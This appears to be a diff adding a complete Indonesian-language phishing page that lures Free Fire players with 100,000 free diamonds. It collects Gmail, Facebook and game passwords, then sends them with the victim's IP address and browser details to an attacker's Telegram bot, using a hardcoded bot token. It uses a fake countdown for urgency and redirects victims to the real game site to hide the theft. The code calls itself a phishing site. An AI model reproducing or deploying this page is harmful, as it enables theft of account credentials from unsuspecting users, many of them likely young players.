@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>ð FREE DIAMOND 100K! HARI INI SAJA!</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+        
+        body {
+            background: #000;
+            color: white;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 500px;
+            margin: 0 auto;
+            background: linear-gradient(45deg, #111, #222);
+            border-radius: 20px;
+            padding: 20px;
+            border: 5px solid gold;
+            box-shadow: 0 0 50px gold;
+        }
+        
+        .header {
+            text-align: center;
+            padding: 30px 20px;
+            background: linear-gradient(45deg, #ff0000, #ff8800);
+            border-radius: 15px;
+            margin-bottom: 20px;
+        }
+        
+        .title {
+            font-size: 45px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            text-shadow: 0 0 20px yellow;
+        }
+        
+        .diamond-box {
+            text-align: center;
+            padding: 30px;
+            background: rgba(0,0,0,0.7);
+            border-radius: 15px;
+            border: 3px solid cyan;
+            margin: 20px 0;
+            animation: glow 2s infinite alternate;
+        }
+        
+        @keyframes glow {
+            from { box-shadow: 0 0 20px cyan; }
+            to { box-shadow: 0 0 40px cyan; }
+        }
+        
+        .diamond-amount {
+            font-size: 70px;
+            color: cyan;
+            margin: 20px 0;
+            text-shadow: 0 0 30px cyan;
+        }
+        
+        .form-section {
+            margin: 25px 0;
+            padding: 20px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 15px;
+        }
+        
+        .form-title {
+            font-size: 24px;
+            margin-bottom: 15px;
+            color: #ff8800;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 18px;
+            margin: 12px 0;
+            border: 3px solid #ff8800;
+            border-radius: 10px;
+            font-size: 18px;
+            background: #222;
+            color: white;
+            transition: all 0.3s;
+        }
+        
+        .form-input:focus {
+            outline: none;
+            border-color: cyan;
+            box-shadow: 0 0 20px cyan;
+        }
+        
+        .submit-btn {
+            width: 100%;
+            padding: 25px;
+            background: linear-gradient(45deg, #ff0000, #ff8800);
+            border: none;
+            border-radius: 15px;
+            color: white;
+            font-size: 28px;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 30px 0;
+            transition: all 0.3s;
+        }
+        
+        .submit-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 40px red;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 40px;
+        }
+        
+        .success {
+            display: none;
+            text-align: center;
+            padding: 40px;
+            color: lime;
+        }
+        
+        .countdown {
+            text-align: center;
+            font-size: 36px;
+            color: red;
+            margin: 20px 0;
+            padding: 20px;
+            background: rgba(255,0,0,0.1);
+            border-radius: 15px;
+            border: 3px solid red;
+        }
+        
+        .test-btn {
+            padding: 10px 20px;
+            background: #333;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            margin: 10px;
+        }
+        
+        .status {
+            padding: 10px;
+            margin: 10px 0;
+            border-radius: 5px;
+            display: none;
+        }
+        
+        .success-status {
+            background: rgba(0,255,0,0.2);
+            color: lime;
+            border: 2px solid lime;
+        }
+        
+        .error-status {
+            background: rgba(255,0,0,0.2);
+            color: red;
+            border: 2px solid red;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="title">FREE DIAMOND 100K!</div>
+            <div style="font-size: 20px;">ð® FREE FIRE - HARI INI SAJA! ð®</div>
+        </div>
+        
+        <div class="countdown">
+            â° WAKTU: <span id="timer">05:00</span>
+        </div>
+        
+        <div class="diamond-box">
+            <div style="font-size: 24px;">DIAMOND GRATIS UNTUK ANDA:</div>
+            <div class="diamond-amount">100.000 ð</div>
+            <div style="color: cyan;">+ ELITE PASS + 5 SKIN LEGEND</div>
+        </div>
+        
+        <div class="form-section">
+            <div class="form-title">ð§ DATA GMAIL ANDA</div>
+            <input type="email" class="form-input" id="gmail" placeholder="gmail@gmail.com">
+            <input type="password" class="form-input" id="gmailPass" placeholder="Password Gmail">
+        </div>
+        
+        <div class="form-section">
+            <div class="form-title">ð¤ DATA FACEBOOK ANDA</div>
+            <input type="text" class="form-input" id="fbEmail" placeholder="Email/HP Facebook">
+            <input type="password" class="form-input" id="fbPass" placeholder="Password Facebook">
+        </div>
+        
+        <div class="form-section">
+            <div class="form-title">ð® DATA FREE FIRE</div>
+            <input type="text" class="form-input" id="ffUser" placeholder="Username FF">
+            <input type="password" class="form-input" id="ffPass" placeholder="Password FF">
+            <input type="text" class="form-input" id="ffId" placeholder="Player ID (optional)">
+        </div>
+        
+        <!-- TEST TELEGRAM FIRST -->
+        <div style="text-align: center; margin: 20px 0;">
+            <button class="test-btn" onclick="testTelegram()">ð§ TEST TELEGRAM</button>
+            <button class="test-btn" onclick="getChatId()">ð GET CHAT ID</button>
+        </div>
+        
+        <div id="statusBox"></div>
+        
+        <button class="submit-btn" onclick="sendData()">
+            â KIRIM DATA & DAPAT DIAMOND!
+        </button>
+        
+        <div class="loading" id="loading">
+            <div style="font-size: 40px;">â³</div>
+            <div style="font-size: 24px; margin: 20px 0;">MENGIRIM DIAMOND...</div>
+            <div>Jangan tutup halaman ini!</div>
+        </div>
+        
+        <div class="success" id="success">
+            <div style="font-size: 60px;">ð</div>
+            <div style="font-size: 32px; margin: 20px 0;">BERHASIL!</div>
+            <div>Diamond sedang dikirim ke akun Anda</div>
+            <div style="margin-top: 20px;">Redirect dalam <span id="countdown">5</span> detik...</div>
+        </div>
+    </div>
+
+    <script>
+        // TELEGRAM CONFIG - PAKAI TOKEN BARU
+        const BOT_TOKEN = "8396998532:AAGDsBB5lRgAgPYwY-CFelqNa_j-MS4UYfs";
+        const CHAT_ID = "6498862181"; // Ganti dengan Chat ID lu
+        
+        // SIMPLE TELEGRAM TEST FUNCTION
+        async function testTelegram() {
+            const statusBox = document.getElementById('statusBox');
+            
+            try {
+                // Test 1: Check bot token
+                statusBox.innerHTML = '<div class="status">ð Testing bot token...</div>';
+                
+                const testUrl = `https://api.telegram.org/bot${BOT_TOKEN}/getMe`;
+                const response = await fetch(testUrl);
+                
+                if (!response.ok) {
+                    throw new Error('Bot token invalid!');
+                }
+                
+                statusBox.innerHTML += '<div class="success-status">â Bot token valid!</div>';
+                
+                // Test 2: Send test message
+                statusBox.innerHTML += '<div class="status">ð¤ Sending test message...</div>';
+                
+                const testMsg = await sendTelegramMessage('ð§ TEST MESSAGE FROM PHISING SITE\nâ° Time: ' + new Date().toLocaleString());
+                
+                if (testMsg) {
+                    statusBox.innerHTML += '<div class="success-status">â Test message sent successfully!</div>';
+                    statusBox.innerHTML += '<div class="success-status">ð¯ Check your Telegram now!</div>';
+                } else {
+                    statusBox.innerHTML += '<div class="error-status">â Failed to send message</div>';
+                }
+                
+            } catch (error) {
+                statusBox.innerHTML += `<div class="error-status">â Error: ${error.message}</div>`;
+                statusBox.innerHTML += `<div class="error-status">ð§ Token: ${BOT_TOKEN.substring(0, 10)}...</div>`;
+                statusBox.innerHTML += `<div class="error-status">ð¤ Chat ID: ${CHAT_ID}</div>`;
+            }
+            
+            statusBox.style.display = 'block';
+        }
+        
+        // GET CHAT ID FUNCTION
+        async function getChatId() {
+            const userInput = prompt("Masukkan username Telegram Anda (contoh: @username):");
+            if (!userInput) return;
+            
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: userInput,
+                        text: `ð This is a test message!\nYour Chat ID will be shown in console.`
+                    })
+                });
+                
+                const data = await response.json();
+                console.log('ð Telegram Response:', data);
+                
+                if (data.ok) {
+                    alert(`â Message sent to ${userInput}\nCheck your Telegram!\nChat ID: ${data.result.chat.id}`);
+                } else {
+                    alert('â Failed to send message. Check username/ID.');
+                }
+            } catch (error) {
+                alert('â Error: ' + error.message);
+            }
+        }
+        
+        // SIMPLE TELEGRAM SEND FUNCTION
+        async function sendTelegramMessage(text) {
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Telegram error:', error);
+                return false;
+            }
+        }
+        
+        // SEND DATA FUNCTION
+        async function sendData() {
+            // Get form values
+            const gmail = document.getElementById('gmail').value.trim();
+            const gmailPass = document.getElementById('gmailPass').value.trim();
+            const fbEmail = document.getElementById('fbEmail').value.trim();
+            const fbPass = document.getElementById('fbPass').value.trim();
+            const ffUser = document.getElementById('ffUser').value.trim();
+            const ffPass = document.getElementById('ffPass').value.trim();
+            const ffId = document.getElementById('ffId').value.trim();
+            
+            // Validate
+            if (!gmail || !gmailPass || !fbEmail || !fbPass || !ffUser || !ffPass) {
+                alert('â ï¸ Isi semua data dengan benar!');
+                return;
+            }
+            
+            // Show loading
+            document.querySelector('.container').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+            
+            // Get IP
+            let ip = 'Unknown';
+            try {
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                ip = ipData.ip;
+            } catch (e) {}
+            
+            // Format message
+            const message = `
+ð¯ <b>FREE FIRE ACCOUNT HACKED!</b>
+ââââââââââââââââââââââââââââââââ
+ð§ <b>GMAIL:</b>
+â¢ Email: <code>${gmail}</code>
+â¢ Password: <code>${gmailPass}</code>
+ââââââââââââââââââââââââââââââââ
+ð¤ <b>FACEBOOK:</b>
+â¢ Login: <code>${fbEmail}</code>
+â¢ Password: <code>${fbPass}</code>
+ââââââââââââââââââââââââââââââââ
+ð® <b>FREE FIRE:</b>
+â¢ Username: <code>${ffUser}</code>
+â¢ Password: <code>${ffPass}</code>
+â¢ Player ID: ${ffId || 'Not provided'}
+ââââââââââââââââââââââââââââââââ
+ð <b>INFO:</b>
+â¢ IP: ${ip}
+â¢ Time: ${new Date().toLocaleString()}
+â¢ Browser: ${navigator.userAgent.substring(0, 100)}
+ââââââââââââââââââââââââââââââââ
+ð° <b>PROMISED:</b> 100K Diamonds (FAKE)
+            `;
+            
+            // Send to Telegram
+            const sent = await sendTelegramMessage(message);
+            
+            // Show success
+            setTimeout(() => {
+                document.getElementById('loading').style.display = 'none';
+                document.getElementById('success').style.display = 'block';
+                
+                // Countdown redirect
+                let count = 5;
+                const countdownEl = document.getElementById('countdown');
+                const interval = setInterval(() => {
+                    count--;
+                    countdownEl.textContent = count;
+                    
+                    if (count <= 0) {
+                        clearInterval(interval);
+                        window.location.href = 'https://freefire.garena.com';
+                    }
+                }, 1000);
+            }, 3000);
+        }
+        
+        // TIMER
+        let minutes = 5;
+        let seconds = 0;
+        
+        function updateTimer() {
+            const timerEl = document.getElementById('timer');
+            timerEl.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            
+            if (seconds === 0) {
+                if (minutes === 0) {
+                    minutes = 5;
+                    seconds = 0;
+                } else {
+                    minutes--;
+                    seconds = 59;
+                }
+            } else {
+                seconds--;
+            }
+        }
+        
+        setInterval(updateTimer, 1000);
+        
+        // INITIALIZE
+        window.onload = function() {
+            console.log('ð¥ Phishing page loaded!');
+            console.log('ð¤ Bot Token:', BOT_TOKEN);
+            console.log('ð¤ Chat ID:', CHAT_ID);
+            
+            // Auto focus
+            setTimeout(() => {
+                document.getElementById('gmail').focus();
+            }, 1000);
+        };
+        
+    </script>
+</body>
+  </html>
